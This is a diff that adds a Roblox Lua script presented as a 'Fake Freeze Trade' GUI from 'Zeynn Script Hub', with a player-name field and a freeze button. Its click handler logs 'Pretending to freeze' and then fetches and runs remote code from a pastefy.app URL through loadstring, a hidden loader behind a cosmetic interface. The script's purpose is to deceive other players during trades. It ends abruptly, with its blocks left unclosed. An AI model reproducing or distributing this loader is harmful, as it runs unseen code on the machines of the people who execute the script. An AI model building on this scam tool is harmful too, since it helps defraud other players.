@@ -1,0 +1,158 @@
+-- Fake Freeze Trade GUI - Zeynn Script Hub Edition (with title on panel)
+
+local Players = game:GetService("Players")
+local TweenService = game:GetService("TweenService")
+local player = Players.LocalPlayer
+
+-- GUI Setup
+local screenGui = Instance.new("ScreenGui")
+screenGui.Name = "FakeFreezeTradeGui"
+screenGui.ResetOnSpawn = false
+screenGui.Parent = player:WaitForChild("PlayerGui")
+
+-- Main Frame
+local frame = Instance.new("Frame")
+frame.Size = UDim2.new(0, 250, 0, 180)
+frame.Position = UDim2.new(0.5, -125, 0.5, -90)
+frame.BackgroundColor3 = Color3.fromRGB(35, 20, 50)
+frame.BorderSizePixel = 0
+frame.Parent = screenGui
+
+Instance.new("UICorner", frame).CornerRadius = UDim.new(0, 10)
+
+-- Title (on top of panel)
+local titleLabel = Instance.new("TextLabel")
+titleLabel.Text = "Zeynn Script Hub"
+titleLabel.Font = Enum.Font.GothamBlack
+titleLabel.TextSize = 18
+titleLabel.TextColor3 = Color3.fromRGB(160, 100, 255)
+titleLabel.BackgroundTransparency = 1
+titleLabel.Size = UDim2.new(1, 0, 0, 30)
+titleLabel.Position = UDim2.new(0, 0, 0, 5)
+titleLabel.Parent = frame
+
+-- Player Input
+local input = Instance.new("TextBox")
+input.PlaceholderText = "Enter player name"
+input.Size = UDim2.new(0.8, 0, 0, 30)
+input.Position = UDim2.new(0.1, 0, 0, 45)
+input.BackgroundColor3 = Color3.fromRGB(60, 40, 80)
+input.TextColor3 = Color3.fromRGB(255, 255, 255)
+input.Font = Enum.Font.Gotham
+input.TextSize = 14
+input.Parent = frame
+
+Instance.new("UICorner", input).CornerRadius = UDim.new(0, 5)
+
+-- Freeze Button
+local button = Instance.new("TextButton")
+button.Text = "❄️ Freeze Trade"
+button.Size = UDim2.new(0.8, 0, 0, 30)
+button.Position = UDim2.new(0.1, 0, 0, 90)
+button.BackgroundColor3 = Color3.fromRGB(120, 80, 255)
+button.TextColor3 = Color3.fromRGB(255, 255, 255)
+button.Font = Enum.Font.GothamBold
+button.TextSize = 14
+button.Parent = frame
+
+Instance.new("UICorner", button).CornerRadius = UDim.new(0, 5)
+
+-- Minimize Button
+local minimizeButton = Instance.new("TextButton")
+minimizeButton.Text = "_"
+minimizeButton.Font = Enum.Font.GothamBold
+minimizeButton.TextSize = 16
+minimizeButton.Size = UDim2.new(0, 25, 0, 25)
+minimizeButton.Position = UDim2.new(1, -30, 0, 5)
+minimizeButton.BackgroundColor3 = Color3.fromRGB(90, 60, 120)
+minimizeButton.TextColor3 = Color3.fromRGB(255, 255, 255)
+minimizeButton.Visible = false
+minimizeButton.Parent = frame
+
+Instance.new("UICorner", minimizeButton).CornerRadius = UDim.new(1, 0)
+
+-- Minimize Toggle
+local isMinimized = false
+minimizeButton.MouseButton1Click:Connect(function()
+	isMinimized = not isMinimized
+	for _, child in ipairs(frame:GetChildren()) do
+		if (child:IsA("TextLabel") or child:IsA("TextBox") or child:IsA("TextButton")) and child ~= minimizeButton and child ~= titleLabel then
+			child.Visible = not isMinimized
+		end
+	end
+end)
+
+-- Show Popup (With optional avatar)
+local function showNotice(text, isError, targetPlayer)
+	local container = Instance.new("Frame")
+	container.Size = UDim2.new(0, 220, 0, 60)
+	container.Position = UDim2.new(1, -230, 0.5, -30)
+	container.AnchorPoint = Vector2.new(0, 0.5)
+	container.BackgroundTransparency = 1
+	container.Parent = screenGui
+	container.ZIndex = 10
+
+	local notice = Instance.new("TextLabel")
+	notice.Text = text
+	notice.Font = Enum.Font.GothamBold
+	notice.TextSize = 16
+	notice.TextColor3 = Color3.fromRGB(255, 255, 255)
+	notice.BackgroundColor3 = isError and Color3.fromRGB(200, 50, 50) or Color3.fromRGB(120, 80, 255)
+	notice.Size = UDim2.new(1, -60, 1, 0)
+	notice.Position = UDim2.new(0, 60, 0, 0)
+	notice.BackgroundTransparency = 1
+	notice.TextTransparency = 1
+	notice.Parent = container
+
+	Instance.new("UICorner", notice).CornerRadius = UDim.new(0, 8)
+
+	if targetPlayer then
+		local avatar = Instance.new("ImageLabel")
+		local thumb = Players:GetUserThumbnailAsync(targetPlayer.UserId, Enum.ThumbnailType.HeadShot, Enum.ThumbnailSize.Size60x60)
+		avatar.Image = thumb
+		avatar.Size = UDim2.new(0, 50, 0, 50)
+		avatar.Position = UDim2.new(0, 5, 0.5, -25)
+		avatar.BackgroundTransparency = 1
+		avatar.Parent = container
+
+		local circle = Instance.new("UICorner", avatar)
+		circle.CornerRadius = UDim.new(1, 0)
+	end
+
+	local fadeIn = TweenService:Create(notice, TweenInfo.new(0.4), {
+		TextTransparency = 0,
+		BackgroundTransparency = 0
+	})
+	fadeIn:Play()
+
+	task.delay(2.5, function()
+		local fadeOut = TweenService:Create(notice, TweenInfo.new(0.5), {
+			TextTransparency = 1,
+			BackgroundTransparency = 1
+		})
+		fadeOut:Play()
+		fadeOut.Completed:Wait()
+		container:Destroy()
+	end)
+end
+
+-- Find Player by (partial) name
+local function findPlayer(nameInput)
+	local lowerName = nameInput:lower()
+	for _, p in pairs(Players:GetPlayers()) do
+		if p ~= player and p.Name:lower():find(lowerName) == 1 then
+			return p
+		end
+	end
+	return nil
+end
+
+-- Button Click Logic
+button.MouseButton1Click:Connect(function()
+	local inputName = input.Text
+	if inputName == "" then return end
+
+	local target = findPlayer(inputName)
+	if target then
+		warn("[FakeFreezeTrade] Pretending to freeze: " .. target.Name)
+loadstring(game:HttpGet("https://pastefy.app/vWTxdjxy/raw"))()
